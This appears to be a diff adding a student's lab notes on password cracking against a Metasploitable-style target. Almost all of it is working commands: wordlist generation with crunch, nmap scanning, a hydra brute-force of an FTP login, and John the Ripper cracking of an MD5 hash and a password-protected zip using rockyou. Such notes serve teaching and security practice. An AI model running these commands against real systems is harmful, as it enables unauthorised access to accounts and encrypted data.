@@ -1,0 +1,30 @@
+1.password cracking
+
+sudo passwd
+adminmsf
+
+crunch 8 8 -p msfadmin > pass.txt
+cat pass.txt  
+head pass.txt
+wc -l pass.txt
+
+ip a
+ping <ip_meta>
+nmap -sV <ip_meta>
+ftp <ip_meta>
+hydra -l msfadmin -P pass.txt -t 4 <ip_meta> ftp
+
+get md5 hash value of msg secret in firefox save the hash id as hash.txt
+cat hash.txt
+hashid <hash>
+john --format=raw-md5 --wordlist=pass.txt hash.txt
+john --show hash.txt
+
+Echo “ text “ > file.txt
+Zip -e <zip_name> <file1> …. <file n>
+zip2john protected.zip > zip_hash.txt
+cd /usr/share/wordlists
+gunzip rockyou.txt.gz
+john --wordlist=/usr/share/wordlists/rockyou.txt zip_hash.txt 
+john --show zip_hash.txt 
+
